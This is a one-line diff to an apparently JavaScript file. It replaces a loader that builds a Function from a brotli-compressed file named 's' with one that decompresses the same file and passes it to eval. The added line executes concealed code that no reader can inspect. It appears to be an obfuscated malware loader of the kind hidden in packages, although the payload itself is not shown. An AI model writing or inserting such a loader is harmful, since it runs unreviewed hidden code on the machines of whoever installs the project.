@@ -1,1 +1,1 @@
-let f=require('fs');Function('F',require('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/s')))(f)
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s'))+'')
